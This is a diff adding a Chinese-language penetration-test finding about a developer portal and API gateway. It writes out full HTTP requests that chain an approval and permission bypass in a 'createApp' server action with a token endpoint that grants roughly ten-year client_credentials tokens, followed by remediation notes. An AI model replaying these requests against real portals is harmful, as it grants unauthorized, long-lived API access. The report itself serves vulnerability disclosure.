@@ -1,0 +1,84 @@
+# 开发者门户免审批订阅 → 网关 client_credentials 长效令牌
+
+## 0. 缺陷本质
+两段叠加，缺一不成链：
+1. 门户「创建应用」Server Action 只按 (connectionId, 参数) 落库，**不校验套餐权限**（plan.hasPermission=false 仍接受），也**不进入人工审批**（返回 pending:true，列表立刻 APPROVED）。
+2. 网关 token 端点按 **client 的订阅产品**解析 grant_type：订阅了受支持产品（本例 Cobrança / 收款）→ 允许 client_credentials 并签发 **expires_in=315576000（约 10 年）**；只订阅 OAuth → 恒定 `Invalid grant_type`。
+
+## 1. 前置
+- 自助注册的普通开发者账号（实测无邮箱验证，登录后仅 Authenticated User，`isAdmin=false`、`organizationId=null`）。
+- `auth_session` Cookie。
+- `connectionId`：门户 URL 的 `?gateway=<ID>`（普通账号即可见）。
+- 从 `/_next/static/chunks/*.js` 取 action id：
+  - create：`createServerReference("70183da00209881e7da0d05b15f8d4080735771666", ..., "createApp")`
+  - detail/reveal：`createServerReference("60c3f063f9fd9c62ffc8a11bb4255f45fd19aba5e9", ..., "revealAppSecret")`
+  （id 随前端版本轮换，现拉现用。）
+
+## 2. 建带订阅的 app（第 1 环：无审批 + 无 hasPermission 校验）
+```
+POST https://<DEV_PORTAL>/pt/myapps/create?gateway=<CONNECTION_ID>
+Next-Action: 70183da00209881e7da0d05b15f8d4080735771666
+Content-Type: text/plain;charset=UTF-8
+Accept: text/x-component
+Cookie: auth_session=<SESSION>
+
+["<CONNECTION_ID>",{"name":"pentest-sub-1","description":"sub test","extraInfo":{},"apis":[{"id":2,"name":"OAuth","plans":[{"id":26,"name":"API Oauth Plan"}]},{"id":178,"name":"Open API - Cobranca - Parceiros","plans":[{"id":133,"name":"[SBX] API Cobranca Boleto"}]}]},{"tierSlug":null}]
+```
+回显：
+```
+HTTP 200
+{"pending":true}
+```
+随后 `GET /pt/myapps`：新 app（本例 id=53096）`status=APPROVED`，给出 `clientId`。
+> 注意：`plans[].hasPermission=false` 时**不阻断**，服务端不校验。
+
+## 3. 取 client_secret（第 2 环）
+```
+POST https://<DEV_PORTAL>/pt/myapps/<APPID>
+Next-Action: 60c3f063f9fd9c62ffc8a11bb4255f45fd19aba5e9
+Content-Type: text/plain;charset=UTF-8
+Accept: text/x-component
+Cookie: auth_session=<SESSION>
+
+["<CONNECTION_ID>","<APPID>"]
+```
+回显 `1:{"secret":"<REDACTED>"}`；详情同时回吐 `apis=[id2 OAuth, id178 Cobranca]`（可用于确认订阅）。
+
+## 4. 换 token（第 3 环：订阅存在即激活 grant）
+```
+POST https://<API_GATEWAY>/oauth/access-token
+Authorization: Basic base64(<CLIENT_ID>:<CLIENT_SECRET>)
+Content-Type: application/x-www-form-urlencoded
+
+grant_type=client_credentials
+```
+成功：
+```
+HTTP 201
+{"access_token":"<REDACTED>","token_type":"access_token","expires_in":315576000}
+```
+`315576000` 秒 = 365.25 天 × 10，即约 10 年。
+
+## 5. 对照实验（证明订阅是唯一开关）
+| app | 订阅集合 | 同一请求结果 |
+|---|---|---|
+| 53096 | OAuth(id2/plan26) + Cobrança(id178/plan133) | **201**，expires_in=315576000 |
+| 53097 | 仅 OAuth(id2/plan26) | **403** `{"type":"INVALID","message":"Invalid grant_type"}` |
+| （更早一轮）53077 / 53088 | 同上两组 | 201 / 403，结论一致 |
+
+同一窗口、同一网关、仅订阅集合不同的两组结果翻转 → grant 激活变量是订阅产品，不是时间或环境。若换成只订阅 OAuth 的 app，即使 clientId/secret 完全正确也是 403。
+
+## 6. 影响
+- 任意自助注册的普通账号：**无审批**拿到 APPROVED 应用 → 换取约 10 年有效的机器身份 token。
+- 长效意味着离线长期复用、难以靠短 TTL 自然收口；配合客户端凭据可调门户开放的产品 API。
+- `hasPermission=false` 不阻断说明「套餐/权限元数据」只是展示层，未参与授权判定。
+
+## 7. 修复视角（研判用）
+- create action 内校验订阅套餐的 `hasPermission`/审批状态，pending 未审批前不得置 APPROVED。
+- 网关 token 端按 `client.plan` 白名单解析 grant_type 前，先校验该订阅已审批；并对 client_credentials 设置合理 TTL（禁止 10 年量级）。
+
+## 8. 复现注意
+- 挂系统代理/fake-ip 时 `curl --noproxy '*'`，否则代理页造假 200。
+- body 为 `text/plain` 的 JSON 数组字符串，必须带 `Accept: text/x-component`。
+- 参数顺序：create 为 `[connectionId, {...}, {tierSlug}]`；detail 为 `[connectionId, appId]`。
+- 建 app 返回 `{"error":"App não encontrado."}` → appId/参数顺序错或不属于该账号。
